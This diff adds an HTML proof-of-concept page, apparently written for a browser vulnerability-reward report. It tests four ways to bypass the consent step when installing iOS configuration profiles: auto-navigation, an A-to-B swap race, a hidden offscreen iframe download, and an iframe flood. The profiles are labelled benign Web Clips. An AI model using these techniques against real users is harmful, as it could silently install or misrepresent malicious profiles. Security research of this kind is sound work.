@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Profile Installation Consent Tests</title>
+</head>
+<body style="margin:0;font-family:-apple-system,sans-serif;background:#111;color:#eee;padding:18px">
+<h2 style="color:#ff6b6b;margin-top:0">Installation Consent Bypass Tests</h2>
+<p style="color:#999;font-size:13px">Benign Web Clips only. Goal: trigger the install sheet without a tap, or make the consent sheet show profile A while profile B installs.</p>
+
+<div style="border:1px solid #333;border-radius:8px;padding:14px;margin-bottom:14px">
+<h3 style="margin-top:0;color:#ffd166">T1: Auto-trigger on load (no user tap)</h3>
+<p style="color:#999;font-size:12px">Navigates to a profile automatically. Bug = install sheet appears without any interaction.</p>
+<button onclick="autoLoad()" style="padding:11px 18px;background:#e63946;color:#fff;border:none;border-radius:8px;font-size:14px;font-weight:600;cursor:pointer;width:100%;max-width:520px">Start T1 (auto-nav in 2s)</button>
+</div>
+
+<div style="border:1px solid #333;border-radius:8px;padding:14px;margin-bottom:14px">
+<h3 style="margin-top:0;color:#ffd166">T2: Consent swap race (A shown, B installs?)</h3>
+<p style="color:#999;font-size:12px">Downloads A, then rapidly downloads B. If sheet still says "SAFE (A)" but "SWAPPED (B)" lands on home screen = TOCTOU consent bypass.</p>
+<button onclick="swapRace()" style="padding:11px 18px;background:#d62828;color:#fff;border:none;border-radius:8px;font-size:14px;font-weight:600;cursor:pointer;width:100%;max-width:520px">Start T2 (A then B)</button>
+</div>
+
+<div style="border:1px solid #333;border-radius:8px;padding:14px;margin-bottom:14px">
+<h3 style="margin-top:0;color:#ffd166">T3: Hidden iframe silent download</h3>
+<p style="color:#999;font-size:12px">Loads the profile in a hidden iframe. Bug = download/install prompt without a visible navigation.</p>
+<button onclick="iframeDl()" style="padding:11px 18px;background:#a4161a;color:#fff;border:none;border-radius:8px;font-size:14px;font-weight:600;cursor:pointer;width:100%;max-width:520px">Start T3 (iframe)</button>
+</div>
+
+<div style="border:1px solid #333;border-radius:8px;padding:14px;margin-bottom:14px">
+<h3 style="margin-top:0;color:#ffd166">T4: Queue flood (multiple pending)</h3>
+<p style="color:#999;font-size:12px">Fires A, B, A, B quickly. Tests whether the pending-profile slot can be desynced from the shown consent.</p>
+<button onclick="flood()" style="padding:11px 18px;background:#6a040f;color:#fff;border:none;border-radius:8px;font-size:14px;font-weight:600;cursor:pointer;width:100%;max-width:520px">Start T4 (flood)</button>
+</div>
+
+<div style="border:1px solid #444;border-radius:8px;padding:14px;background:#1a1a2e">
+<h4 style="margin-top:0;color:#aaa">After each test, check:</h4>
+<ul style="color:#888;font-size:13px;line-height:1.7">
+<li>Did an install sheet appear <b>without</b> you tapping Install?</li>
+<li>On the sheet, which name shows — "SAFE (A)" or "SWAPPED (B)"?</li>
+<li>After installing, which Web Clip lands on the home screen (A=example.com, B=attacker.example)?</li>
+<li>Mismatch between shown vs installed = <b>consent bypass</b>.</li>
+</ul>
+</div>
+
+<div id="iframes"></div>
+<script>
+var BASE='https://artha231.github.io/chrome-vrp-poc/';
+var A=BASE+'consent-A.mobileconfig';
+var B=BASE+'consent-B.mobileconfig';
+
+function autoLoad(){ setTimeout(function(){ location.href=A; }, 2000); }
+
+function swapRace(){
+  // show A first
+  location.href=A;
+  // then immediately swap the pending download to B
+  setTimeout(function(){ location.href=B; }, 300);
+  setTimeout(function(){ location.href=B; }, 1200);
+}
+
+function iframeDl(){
+  var f=document.createElement('iframe');
+  f.style.cssText='width:1px;height:1px;opacity:0;position:absolute;left:-9999px';
+  f.src=A;
+  document.getElementById('iframes').appendChild(f);
+}
+
+function flood(){
+  var seq=[A,B,A,B,B];
+  seq.forEach(function(u,i){
+    setTimeout(function(){
+      var f=document.createElement('iframe');
+      f.style.cssText='width:1px;height:1px;opacity:0;position:absolute;left:-9999px';
+      f.src=u;
+      document.getElementById('iframes').appendChild(f);
+    }, i*200);
+  });
+  // final visible navigation to B
+  setTimeout(function(){ location.href=B; }, 1500);
+}
+</script>
+</body>
+</html>
